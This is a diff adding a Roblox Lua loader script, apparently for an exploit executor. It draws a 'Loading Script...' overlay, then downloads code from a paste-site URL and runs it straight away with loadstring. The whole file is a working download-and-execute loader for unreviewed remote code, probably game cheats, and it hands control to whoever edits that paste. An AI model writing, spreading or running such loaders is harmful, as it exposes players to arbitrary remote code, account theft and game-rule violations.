@@ -1,0 +1,58 @@
+local URL = "https://paste.fe4r.click/raw/d6c20675-54f0-4774-8067-fa922a0732e0"
+local Players = game:GetService("Players")
+
+local function getParentGui()
+	local ok, core = pcall(function() return game:GetService("CoreGui") end)
+	return (ok and core) or Players.LocalPlayer:WaitForChild("PlayerGui")
+end
+
+local parentGui = getParentGui()
+if parentGui:FindFirstChild("Sea2LoadingTopGui") then
+	parentGui.Sea2LoadingTopGui:Destroy()
+end
+
+local loadGui = Instance.new("ScreenGui")
+loadGui.Name = "Sea2LoadingTopGui"
+loadGui.IgnoreGuiInset = true
+loadGui.ResetOnSpawn = false
+loadGui.DisplayOrder = 999999
+loadGui.Parent = parentGui
+
+local box = Instance.new("Frame")
+box.Size = UDim2.new(0, 260, 0, 70)
+box.Position = UDim2.new(0.5, -130, 0.15, 0)
+box.BackgroundColor3 = Color3.fromRGB(16, 18, 26)
+box.BorderSizePixel = 0
+box.Parent = loadGui
+Instance.new("UICorner", box).CornerRadius = UDim.new(0, 10)
+
+local lbl = Instance.new("TextLabel")
+lbl.Size = UDim2.new(1, -16, 1, 0)
+lbl.Position = UDim2.new(0, 8, 0, 0)
+lbl.BackgroundTransparency = 1
+lbl.Text = "Loading Script..."
+lbl.TextColor3 = Color3.fromRGB(0, 225, 255)
+lbl.Font = Enum.Font.GothamBold
+lbl.TextSize = 20
+lbl.Parent = box
+
+task.spawn(function()
+	local t0 = os.clock()
+	local okGet, src = pcall(function()
+		return game:HttpGet(URL)
+	end)
+	local t1 = os.clock()
+	print(string.format("[Speed] HttpGet: %.2fs | OK: %s", t1 - t0, tostring(okGet)))
+
+	if okGet and src and #src > 0 then
+		local okRun, err = pcall(function()
+			loadstring(src)()
+		end)
+		local t2 = os.clock()
+		print(string.format("[Speed] Run: %.2fs | OK: %s | Err: %s", t2 - t1, tostring(okRun), tostring(err)))
+	end
+
+	if loadGui and loadGui.Parent then
+		loadGui:Destroy()
+	end
+end)
